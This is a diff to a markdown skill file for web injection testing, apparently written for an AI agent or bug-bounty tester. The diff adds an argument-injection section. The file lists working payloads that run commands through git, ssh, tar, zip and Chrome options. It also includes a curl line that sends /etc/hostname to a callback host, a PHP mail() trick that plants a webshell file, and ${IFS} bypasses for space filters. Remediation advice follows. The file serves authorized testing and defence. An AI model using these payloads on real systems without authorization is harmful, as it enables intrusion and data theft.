@@ -1,19 +1,13 @@
 ---
 name: web-injection
 description: >-
-  Hunt injection where untrusted input reaches an interpreter (OWASP A03). Covers
-  SQL injection (error/boolean/time-based/union, modern ORM raw-fragment and
-  second-order), NoSQL injection (MongoDB/Mongoose operator injection, $where/
-  $regex/$ne), LDAP & XPath injection (auth bypass, blind attribute exfil), OS
-  command injection (blind + OOB), server-side template injection (Jinja2/Twig/
-  Freemarker/ERB/Velocity/Smarty → RCE), and XML external entity injection (file
-  read, SSRF, OOB/blind, XXE-to-RCE). Explains detection probes, engine/DBMS
-  fingerprinting, confirmation gates (error vs time vs OOB), WAF bypass, and the
-  escalation to RCE. Use when a parameter, JSON field, header, filename, XML body,
-  or template value flows into a database, directory service, shell, template
-  engine, or XML parser. SSRF, LFI/path-traversal, insecure deserialization, and
-  file-upload→RCE are owned by `web-server-side`; client-side injection (XSS) by
-  `web-client-side`. Follows the gates in `methodology`.
+  Hunt injection where untrusted input reaches an interpreter: SQLi, NoSQLi,
+  LDAP/XPath, OS command and argument injection, server-side template injection and XXE, with
+  detection probes, DBMS/engine fingerprinting, confirmation gates and RCE
+  escalation. Use when a parameter, JSON field, header, filename, XML body or
+  template value flows into a database, directory, shell, template engine or XML
+  parser. SSRF, LFI, deserialization and uploads are in `web-server-side`; XSS is in
+  `web-client-side`.
 ---
 
 # Web Injection (A03) — input reaches an interpreter
@@ -51,7 +45,9 @@ Error strings fingerprint the DBMS (`ORA-`, `PostgreSQL`, `SQLiteException`,
 --dbms=<detected> --dbs --threads=4` (ghauri is a lighter alternative).
 
 **Modern variants that still pay:** ORM raw-fragment SQLi (Django `.extra()`/
-`RawSQL` CVE-2024-42005, Sequelize, Rails `where("...#{x}")`); second-order (input
+`RawSQL` misuse, Sequelize, Rails `where("...#{x}")`; plus ORM-internal bugs such as
+Django CVE-2024-42005 — `values()`/`values_list()` on a `JSONField` with attacker-
+controlled JSON keys, fixed in 4.2.15 / 5.0.8); second-order (input
 stored then used unsanitized in a later query, e.g. SOQL); time-based blind in a
 GraphQL resolver; SQLi behind an OIDC/proxy backend. NoSQL operator injection is a
 separate section below.
@@ -102,8 +98,34 @@ XML data stores. On non-AD directories, `{SSHA}`/`{CRYPT}` `userPassword` exfil.
 # windows: & whoami   | ping -n 5 OAST
 ```
 Blind is the common case: **OOB callback or time delay is the proof** (per
-`methodology`). RCE = Critical. Argument injection (into a called binary) and
-`$IFS`/brace-expansion bypasses when spaces are filtered.
+`methodology`). RCE = Critical. When spaces are filtered, use `${IFS}`
+(`ping${IFS}-c5${IFS}OAST`) or, only in bash, brace expansion (`{ping,-c5,OAST}`).
+
+### Argument injection (no shell characters needed)
+
+Your value becomes an **argument** of a program, so `;` and `|` do nothing. But a value that starts
+with `-` is read as an **option**. Quoting (`escapeshellarg`, `shlex.quote`) does not stop this.
+
+**Detect:** send `--version` or `--help` as the value. Version text, usage text or a new kind of error
+means your value is read as an option. Look at features that call a tool: git import, archive or
+backup, PDF or screenshot export, "test SSH connection", mail sending.
+```
+# CMD = a harmless callback such as: nslookup <tag>.OAST
+git clone / fetch / ls-remote    --upload-pack=CMD;
+ssh / scp / sftp                 -oProxyCommand=CMD
+tar (creating an archive)        --checkpoint=1   and   --checkpoint-action=exec=CMD
+zip                              -T   and   -TT CMD
+find                             -exec CMD ;
+headless Chrome                  --gpu-launcher=CMD
+psql                             -o|CMD
+curl (files only, no command)    -o /path   writes a file
+                                 -T /etc/hostname http://OAST/   sends a file out
+PHP mail() 5th parameter         -OQueueDirectory=/tmp -X/webroot/x.php   writes a log you control
+                                 (PHPMailer before 5.2.18, CVE-2016-10033)
+PHP-CGI on Windows               CVE-2024-4577: %AD is read as "-"  (before 8.1.29, 8.2.20, 8.3.8)
+```
+Lines with two options need two values that you control. More programs: SonarSource's *Argument
+Injection Vectors* list. `git clone ext::…` is blocked by default in current git.
 
 ## Server-side template injection (SSTI)
 
@@ -161,6 +183,7 @@ context (header/cookie/JSON vs query). A WAF 403 is a blocker, not a verdict —
 | SQLi | extracted row / boolean oracle / 3-payload time differential |
 | NoSQLi | auth bypassed or data returned that your account shouldn't see |
 | cmdi | command output reflected or OOB callback |
+| argument injection | OOB callback or a file you can read back; version text alone is only a signal |
 | SSTI | arithmetic evaluated → then command output / OOB for RCE claim |
 | XXE | file contents returned, or OOB DTD callback for blind |
 
@@ -169,13 +192,15 @@ context (header/cookie/JSON vs query). A WAF 403 is a blocker, not a verdict —
 Parameterized queries / prepared statements (never string-build SQL); allow-list
 input types and reject operators in auth fields (NoSQL); escape LDAP/XPath
 metacharacters; never pass user input to a shell — use arg arrays / avoid
-`system()`; sandbox or avoid user-controlled templates (logic-less engines);
+`system()`; put `--` before user values and reject values that start with `-`;
+sandbox or avoid user-controlled templates (logic-less engines);
 disable DTD/external-entity resolution in the XML parser (`FEATURE_SECURE_PROCESSING`,
 `disallow-doctype-decl`).
 
 ## Handoffs
 
-- SSRF, LFI/path-traversal, deserialization, file-upload→RCE → `web-server-side`.
+- SSRF, LFI/path-traversal, deserialization, file-upload→RCE → `web-server-side`, which also
+  has the "you have X, try Y" map from any foothold to RCE.
 - XSS / client-side template injection → `web-client-side`.
 - API-specific injection framing (GraphQL resolver SQLi, etc.) → `api-discovery-testing`.
 - Verify-or-kill, OOB gate, WAF handling → `methodology`. Write-up → `reporting`.
